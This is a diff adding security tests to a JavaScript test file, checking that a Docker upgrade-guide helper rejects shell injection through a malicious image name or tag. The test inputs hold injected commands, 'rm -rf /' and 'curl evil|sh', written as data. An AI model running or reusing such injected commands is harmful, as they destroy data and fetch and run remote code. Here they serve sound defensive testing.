@@ -64,6 +64,24 @@ test('resolveDockerUpgradeGuide tailors commands by deployFlavor and configuredI
   const selfHosted = resolveDockerUpgradeGuide('self-hosted', null, 'v0.9.11')
   assert.equal(selfHosted.canCopyCommand, false)
   assert.ok(selfHosted.hint.includes('git pull'))
+
+  // Malicious manifest image/tag cannot poison shell commands
+  const evilImage = resolveDockerUpgradeGuide(
+    'docker-official',
+    'ghcr.io/oinzc/flame-contractor:edge',
+    'v0.9.11',
+    'evil.example/pwn;rm -rf /',
+  )
+  assert.ok(evilImage.primaryCommand.includes('ghcr.io/oinzc/flame-contractor:v0.9.11'))
+  assert.ok(!evilImage.primaryCommand.includes('evil.example'))
+
+  const evilTag = resolveDockerUpgradeGuide(
+    'docker-official',
+    'ghcr.io/oinzc/flame-contractor:edge',
+    'v0.9.11;curl evil|sh',
+  )
+  assert.equal(evilTag.canCopyCommand, false)
+  assert.equal(evilTag.pinnedCommand, null)
 })
 
 test('isAllowedProjectExternalUrl allows official website and R2 windows assets while rejecting spoofs', () => {
